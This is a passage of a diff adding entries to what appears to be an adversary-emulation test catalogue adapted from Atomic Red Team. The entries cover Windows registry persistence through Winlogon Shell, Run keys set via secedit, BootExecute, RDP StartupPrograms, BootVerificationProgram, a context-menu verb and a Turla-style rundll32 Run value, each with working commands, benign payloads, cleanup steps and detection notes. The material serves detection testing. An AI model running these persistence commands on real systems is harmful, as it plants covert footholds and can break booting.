+        Set-ItemProperty -Path "HKLM:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon" -Name "Shell" -Value "$newvalue"
+        if ((Get-ItemPropertyValue -Path "HKLM:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon" -Name "Shell") -notlike "*, #{payload}") { Write-Error "Shell was not changed"; exit 1 }
+    success_criteria: The Shell value ends with the appended payload.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Any change to Winlogon Shell away from explorer.exe is a high-fidelity persistence signal.
+      false_positives: Kiosk builds replace the shell deliberately; they are configured, not changed at run time.
+    references:
+      - https://attack.mitre.org/techniques/T1547/001/
+      - https://attack.mitre.org/techniques/T1547/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.001/T1547.001.yaml
+
+  - id: 250e3c1a-b6dc-41dd-92cf-97e1698dd428
+    name: Run key value created through a secedit security template
+    description: |
+      Imports a security template whose [Registry Values] section adds a "calc" value to HKLM Run, then applies it with secedit /configure, so the Run key is written by the Security Configuration Engine rather than reg.exe.
+    source:
+      type: art
+      art_guid: 14fdc3f1-6fc3-4556-8d36-aa89d9d42d02
+      art_name: secedit used to create a Run key in the HKLM Hive
+      changes: ART's UTF-16 template is written inline and the secedit database lives in its own folder (ART writes
+        it to the current directory); the runner records the Run value and restores it; success checks the value.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      work_folder:
+        description: Folder for the template and secedit database.
+        type: path
+        default: $env:TEMP\simtest-secedit
+    registry:
+      - key: HKLM\Software\Microsoft\Windows\CurrentVersion\Run
+        value: calc
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "#{work_folder}" | Out-Null
+        $ini = "[Unicode]`r`nUnicode=yes`r`n[Registry Values]`r`nMACHINE\Software\Microsoft\Windows\CurrentVersion\Run\calc=1,calc.exe`r`n[Version]`r`nsignature=`"`$CHICAGO`$`"`r`nRevision=1`r`n"
+        Set-Content -Path "#{work_folder}\regtemplate.ini" -Value $ini -Encoding Unicode
+        secedit /import /db "#{work_folder}\simtest.db" /cfg "#{work_folder}\regtemplate.ini"
+        secedit /configure /db "#{work_folder}\simtest.db"
+        if (-not (Get-ItemProperty "HKLM:\Software\Microsoft\Windows\CurrentVersion\Run" -Name calc -ErrorAction SilentlyContinue)) { Write-Error "secedit did not write the Run value"; exit 1 }
+    success_criteria: secedit applies the template and the calc value exists under HKLM Run.
+    cleanup:
+      shell: powershell
+      command: Remove-Item "#{work_folder}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{work_folder}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: secedit.exe /configure outside Group Policy processing, followed by Run key changes.
+      false_positives: Administrators applying security baselines by hand.
+    references:
+      - https://attack.mitre.org/techniques/T1547/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.001/T1547.001.yaml
+
+  - id: 514c07dd-2614-4c64-8933-22e239974315
+    name: Session Manager BootExecute value modified
+    description: |
+      Changes the BootExecute multi-string value, which lists native programs run by the Session Manager early in boot. The test value mimics a typo of the normal autocheck entry. A broken value affects boot, so the runner restores the exact original; run only on lab hosts.
+    source:
+      type: art
+      art_guid: befc2b40-d487-4a5a-8813-c11085fb5672
+      art_name: Modify BootExecute Value
+      changes: The runner records and restores the value (ART exports the whole Session Manager key into the ART folder
+        and imports it back); success checks the new value.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      registry_value:
+        description: New BootExecute entry.
+        type: string
+        default: autocheck autoche *
+    registry:
+      - key: HKLM\SYSTEM\CurrentControlSet\Control\Session Manager
+        value: BootExecute
+    execute:
+      shell: powershell
+      command: |
+        Set-ItemProperty -Path "HKLM:\SYSTEM\CurrentControlSet\Control\Session Manager" -Name "BootExecute" -Value "#{registry_value}" -Type MultiString
+        if ((Get-ItemProperty "HKLM:\SYSTEM\CurrentControlSet\Control\Session Manager").BootExecute -notcontains "#{registry_value}") { Write-Error "BootExecute was not changed"; exit 1 }
+    success_criteria: BootExecute holds the new entry.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry value"
+    analyst_notes:
+      triage: Any change to BootExecute away from 'autocheck autochk *' outside disk or backup software installs.
+      false_positives: Some disk tools and backup software add BootExecute entries.
+    references:
+      - https://attack.mitre.org/techniques/T1547/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.001/T1547.001.yaml
+
+  - id: 7236fa97-947a-41b1-8488-c279eb8991d2
+    name: Program started at every new RDP session (rdpwd StartupPrograms)
+    description: Changes the rdpwd StartupPrograms value (normally rdpclip) so a program starts in every new Remote
+      Desktop session.
+    source:
+      type: art
+      art_guid: b051b3c0-66e7-4a81-916d-e6383bd3a669
+      art_name: Allowing custom application to execute during new RDP logon session
+      changes: The runner restores the exact previous value (ART assumes it was rdpclip); the exit code is the success
+        check.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      malicious_app:
+        description: Program started in RDP sessions.
+        type: string
+        default: calc
+    registry:
+      - key: HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server\Wds\rdpwd
+        value: StartupPrograms
+    execute:
+      shell: cmd
+      command: reg add "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server\Wds\rdpwd" /f /v StartupPrograms /t
+        REG_SZ /d "#{malicious_app}"
+    success_criteria: reg.exe writes StartupPrograms and exits 0.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry value"
+    analyst_notes:
+      triage: StartupPrograms values other than rdpclip are high fidelity.
+      false_positives: Very rare.
+    references:
+      - https://attack.mitre.org/techniques/T1547/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.001/T1547.001.yaml
+
+  - id: 81aaa907-8d51-44ff-91c1-5908f4a150d7
+    name: Boot Verification Program key created
+    description: Creates the BootVerificationProgram key with an ImagePath, so the Service Control Manager runs that
+      program after a successful boot.
+    source:
+      type: art
+      art_guid: 6e1666d5-3f2b-4b9a-80aa-f011322380d4
+      art_name: Creating Boot Verification Program Key for application execution during successful boot
+      changes: Adds /f so reg.exe does not stop at an overwrite prompt; the runner records the value and removes only
+        the key it created (ART deletes the key even if it existed before); the exit code is the success check.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      malicious_file:
+        description: Program run after a successful boot.
+        type: path
+        default: C:\Program Files\Internet Explorer\iexplore.exe
+    registry:
+      - key: HKLM\System\CurrentControlSet\Control\BootVerificationProgram
+        value: ImagePath
+    execute:
+      shell: cmd
+      command: reg add HKLM\System\CurrentControlSet\Control\BootVerificationProgram /v ImagePath /t REG_SZ /d "#{malicious_file}"
+        /f
+    success_criteria: reg.exe writes ImagePath under BootVerificationProgram and exits 0.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry value"
+    analyst_notes:
+      triage: The BootVerificationProgram key is almost never present; its creation is high fidelity.
+      false_positives: Very rare.
+    references:
+      - https://attack.mitre.org/techniques/T1547/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.001/T1547.001.yaml
+
+  - id: b100bdcf-5078-4392-b16b-75685abfc1a5
+    name: Desktop right-click menu entry that launches a program
+    description: Adds a "Size Modify" entry to the desktop background context menu whose command runs calc.exe, giving
+      the attacker a launch point users click.
+    source:
+      type: art
+      art_guid: de47f4a0-2acb-416d-9a6b-cee584a4c4d1
+      art_name: Add persistence via Windows Context Menu
+      changes: The runner records the value and removes the keys it created; the exit code is the success check.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKCR\Directory\Background\shell\Size Modify\command
+        value: ''
+    execute:
+      shell: cmd
+      command: reg add "HKEY_CLASSES_ROOT\Directory\Background\shell\Size Modify\command" /ve /t REG_SZ /d "C:\Windows\System32\calc.exe"
+        /f
+    success_criteria: reg.exe writes the context-menu command and exits 0.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry value"
+    analyst_notes:
+      triage: New verbs under Directory\Background\shell or *\shell pointing at unusual programs.
+      false_positives: Software such as archivers and editors adds context-menu entries.
+    references:
+      - https://attack.mitre.org/techniques/T1547/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.001/T1547.001.yaml
+
+  - id: 82715852-21bb-4ac6-834f-a416cb4eb01e
+    name: Turla Mosquito Run value that loads a DLL export with rundll32
+    description: |
+      Adds an auto_update Run value that starts rundll32.exe with a DLL export (StartRoutine), as Turla's Mosquito backdoor does. The DLL is Atomic Red Team's benign test DLL; it is not loaded during the test.
+    source:
+      type: art
+      art_guid: 522c390e-8c86-497c-b37e-79a4eb072a89
+      art_name: Turla Mosquito Run Key Persistence via rundll32 DLL Export
+      changes: The DLL comes from the hash-pinned manifest; the runner records the Run value and restores it (ART
+        exports and re-imports the whole Run key, which can undo unrelated changes made meanwhile); success checks
+        the value.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    threat_actors:
+      - G0010
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - tool: art-calc-dll
+    registry:
+      - key: HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+        value: auto_update
+    execute:
+      shell: powershell
+      command: |
+        $runValue = "rundll32.exe `"#{tool:art-calc-dll}`", StartRoutine"
+        New-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" -Name "auto_update" -Value $runValue -PropertyType String -Force | Out-Null
+        if ((Get-ItemProperty "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" -Name auto_update -ErrorAction SilentlyContinue).auto_update -ne $runValue) { Write-Error "the Run value was not written"; exit 1 }
+    success_criteria: The auto_update Run value runs rundll32.exe with the DLL's StartRoutine export.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry value"
+    analyst_notes:
+      triage: Run values that start rundll32.exe with a DLL in a user-writable path are high fidelity.
+      false_positives: A few legacy applications.
+    references:
+      - https://attack.mitre.org/techniques/T1547/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.001/T1547.001.yaml
